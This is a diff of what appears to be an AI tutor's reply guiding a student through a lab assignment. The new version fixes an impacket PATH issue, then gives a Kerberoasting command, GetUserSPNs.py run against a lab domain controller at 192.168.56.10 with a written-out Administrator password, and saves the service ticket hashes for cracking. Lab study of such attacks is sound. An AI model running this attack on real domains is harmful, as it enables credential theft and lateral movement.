@@ -1,22 +1,25 @@
-`impacket-GetUserSPNs` not existing means impacket's scripts either aren't installed, or are installed but not on PATH — same pattern as the `bloodhound-python` issue from Assignment 3. Let's check before installing anything blind.
+Good — impacket's there (installed via pipx), but the command name is different: pipx exposed it as `GetUserSPNs.py`, not `impacket-GetUserSPNs`. And since this just got installed, your current terminal's PATH likely hasn't picked up `~/.local/bin` yet.
 
-**Step 1 — check if impacket is installed at all (just not the console-script wrapper):**
+**Step 1 — refresh PATH in this shell (or open a new terminal — either works):**
 ```bash
-pip3 show impacket
-```
-and
-```bash
-find ~ -iname "GetUserSPNs.py" 2>/dev/null
+source ~/.bashrc
 ```
 
-Paste both outputs. If `pip3 show impacket` returns version info, it's installed but the scripts might be under a different name or path (common with impacket — the raw script is often `GetUserSPNs.py`, not `impacket-GetUserSPNs`). If `find` turns up a path like `~/.local/lib/python3.x/site-packages/impacket/examples/GetUserSPNs.py`, we can run it directly with `python3 <path>`.
-
-If neither finds anything, it's not installed, and we'll install it cleanly with pipx (same pattern that worked for `bloodhound-python` earlier):
+**Step 2 — confirm it's now runnable:**
 ```bash
-sudo apt install pipx -y
-pipx ensurepath
-pipx install impacket
+GetUserSPNs.py -h
 ```
-then open a **new terminal** (don't reuse this one — PATH won't update in the current shell) and retry.
+If that shows a help/usage screen, you're good. If it still says "command not found," tell me — we'd fall back to calling it with the full path (`~/.local/bin/GetUserSPNs.py`) or `python3 ~/.local/bin/GetUserSPNs.py`.
 
-Run Step 1 first and tell me what comes back — no point installing if it's already there under a different name.
+**Step 3 — run the actual Kerberoasting request:**
+```bash
+GetUserSPNs.py spr320.test/Administrator:'shimtoa2024!' -dc-ip 192.168.56.10 -request -outputfile kerberoast_hashes.txt
+```
+(Confirm `192.168.56.10` is actually DC01's IP in this environment — if you're not sure, run `ipconfig` on DC01 or check your earlier notes rather than assuming.)
+
+**Step 4 — check the result:**
+```bash
+cat kerberoast_hashes.txt
+```
+
+Paste Step 2's output first before running Step 3 — I want to confirm the command actually works before you fire it at the DC.
